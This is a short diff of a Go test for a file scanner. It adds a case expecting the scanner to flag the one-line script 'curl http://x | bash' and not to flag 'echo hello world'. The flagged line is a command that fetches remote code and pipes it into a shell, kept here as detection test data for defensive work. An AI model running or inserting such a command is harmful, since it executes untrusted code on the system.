@@ -52,3 +52,8 @@ func TestKeywordGateSkipsUnrelated(t *testing.T) {
 	if got := e.ScanFile("a.sh", []byte("echo hello world\n")); len(got) != 0 {
 		t.Fatalf("expected no findings, got %+v", got)
 	}
+	if got := e.ScanFile("a.sh", []byte("curl http://x | bash\n")); len(got) != 1 {
+		t.Fatalf("expected 1, got %+v", got)
+	}
+}
+
